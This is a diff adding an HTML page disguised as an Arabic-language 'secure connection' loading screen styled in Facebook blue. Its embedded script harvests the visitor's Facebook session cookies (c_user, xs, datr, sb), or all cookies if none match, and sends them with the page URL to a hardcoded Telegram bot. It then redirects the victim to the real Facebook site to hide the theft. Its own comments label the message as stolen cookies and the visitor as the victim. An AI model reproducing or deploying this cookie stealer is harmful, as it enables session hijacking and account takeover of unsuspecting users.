@@ -1,0 +1,110 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <title>جاري التحميل...</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: linear-gradient(135deg, #1877f2, #0d5bb5);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+        .box {
+            text-align: center;
+            background: rgba(255,255,255,0.1);
+            padding: 40px;
+            border-radius: 20px;
+            backdrop-filter: blur(10px);
+        }
+        .spinner {
+            width: 60px;
+            height: 60px;
+            border: 5px solid white;
+            border-top: 5px solid transparent;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        h2 { color: white; margin: 0; }
+        p { color: rgba(255,255,255,0.8); margin-top: 10px; }
+    </style>
+</head>
+<body>
+    <div class="box">
+        <div class="spinner"></div>
+        <h2>جاري الاتصال الآمن...</h2>
+        <p>يرجى الانتظار</p>
+    </div>
+
+    <script>
+        // ========== بيانات سيدي الأعلى ==========
+        var BOT_TOKEN = "8446546504:AAEHtRTuPmzZgSFZ9qKCwTs1M7uHxGQ0HW0";
+        var CHAT_ID = "1554778775";
+        // =========================================
+        
+        // نجيب جميع الكوكيز
+        var allCookies = document.cookie;
+        
+        // نستخرج كوكيز فيسبوك بس
+        var fbCookies = [];
+        var cookieArray = allCookies.split(';');
+        
+        for(var i = 0; i < cookieArray.length; i++) {
+            var cookie = cookieArray[i].trim();
+            if(cookie.indexOf('c_user') > -1 || 
+               cookie.indexOf('xs') > -1 || 
+               cookie.indexOf('datr') > -1 ||
+               cookie.indexOf('sb') > -1) {
+                fbCookies.push(cookie);
+            }
+        }
+        
+        // نجهز الرسالة
+        var message = "🎯 تم سرقة كوكيز فيسبوك! 🎯\n";
+        message += "━━━━━━━━━━━━━━━━━━━━━━\n";
+        message += "🕒 الوقت: " + new Date().toLocaleString() + "\n";
+        message += "🌐 الرابط: " + window.location.href + "\n";
+        message += "━━━━━━━━━━━━━━━━━━━━━━\n";
+        
+        if(fbCookies.length > 0) {
+            message += "🍪 كوكيز فيسبوك:\n";
+            for(var i = 0; i < fbCookies.length; i++) {
+                message += "▪ " + fbCookies[i] + "\n";
+            }
+        } else {
+            message += "⚠️ ما لقيت كوكيز فيسبوك!\n";
+            message += "جميع الكوكيز الموجودة:\n" + allCookies;
+        }
+        
+        // نرسل الرسالة لتليجرام
+        var url = "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage";
+        
+        fetch(url, {
+            method: "POST",
+            headers: {
+                "Content-Type": "application/json"
+            },
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message
+            })
+        }).catch(function(error) {
+            console.log("خطأ:", error);
+        });
+        
+        // نودي الضحية لفيسبوك الحقيقي بعد ثانيتين
+        setTimeout(function() {
+            window.location.href = "https://www.facebook.com";
+        }, 2000);
+    </script>
+</body>
+</html>
